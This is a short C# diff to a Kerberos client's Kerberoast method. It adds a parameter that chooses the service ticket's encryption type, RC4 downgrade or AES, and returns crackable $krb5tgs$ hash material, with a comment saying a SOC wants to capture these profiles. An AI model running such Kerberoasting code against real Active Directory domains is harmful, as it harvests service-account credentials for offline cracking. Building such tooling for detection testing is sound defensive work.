@@ -274,15 +274,18 @@ public static class KerberosClient
     /// the Kerberoast hash string (<paramref name="account"/> is the owning account's name, used only
     /// to label the hash). Throws with the KDC error on failure.
     /// </summary>
-    public static string Kerberoast(string kdcHost, Tgt tgt, string spn, string account, int port = 88)
+    public static string Kerberoast(string kdcHost, Tgt tgt, string spn, string account,
+        int serviceEtype = Krb5Constants.Rc4Hmac, int port = 88)
     {
         DateTimeOffset now = DateTimeOffset.UtcNow;
         DateTimeOffset till = WindowsForeverTill;
         uint nonce = (uint)RandomNumberGenerator.GetInt32(int.MaxValue);
         byte[] confounder = Krb5Cipher.NewConfounder(tgt.SessionKeyEtype); // sized to the TGT etype (RC4 8, AES 16)
 
-        // Force a roastable RC4 service ticket regardless of the TGT's etype (the classic Kerberoast).
-        byte[] req = TgsReq.Build(tgt, spn, nonce, till, now, now.Microsecond, confounder, serviceEtype: Krb5Constants.Rc4Hmac);
+        // The service ticket's enc-part etype is forced to serviceEtype: RC4 (23) is the classic
+        // crackability downgrade; AES-256 (18) / AES-128 (17) exercise the modern roast path and
+        // produce $krb5tgs$18/17 material — both profiles the SOC wants to capture and diff.
+        byte[] req = TgsReq.Build(tgt, spn, nonce, till, now, now.Microsecond, confounder, serviceEtype: serviceEtype);
         TgsRep rep = TgsRep.Parse(KerberosTcpClient.SendReceive(kdcHost, req, port));
         if (!rep.IsTgsRep)
         {
